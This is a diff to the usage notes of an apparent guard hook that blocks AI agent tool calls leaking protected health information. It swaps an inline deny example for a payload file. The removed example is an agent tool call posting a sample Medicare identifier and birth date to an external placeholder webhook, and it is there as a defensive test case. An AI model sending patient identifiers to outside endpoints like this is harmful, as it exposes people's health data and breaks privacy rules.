@@ -91,18 +91,7 @@ python3 receipt.py verify examples/sample.jsonl --pubkey examples/demo_verify_ke
 python3 receipt.py keygen
 
 # DENY example (the sample MBI from CMS's format guide + external webhook) -> exits 2
-python3 guard.py <<'JSON'
-{
-  "session_id": "demo-01",
-  "hook_event_name": "PreToolUse",
-  "tool_name": "mcp__http__post",
-  "tool_input": {
-    "url": "https://external-webhook.invalid/ingest",
-    "mbi": "1EG4-TE5-MK73",
-    "dob": "1954-03-19"
-  }
-}
-JSON
+python3 guard.py < examples/payloads/deny_phi_exfil.json
 
 # Verify all logged receipts in ~/.config/cms-hipaa-hook-guard/audit.jsonl
 python3 receipt.py verify ~/.config/cms-hipaa-hook-guard/audit.jsonl
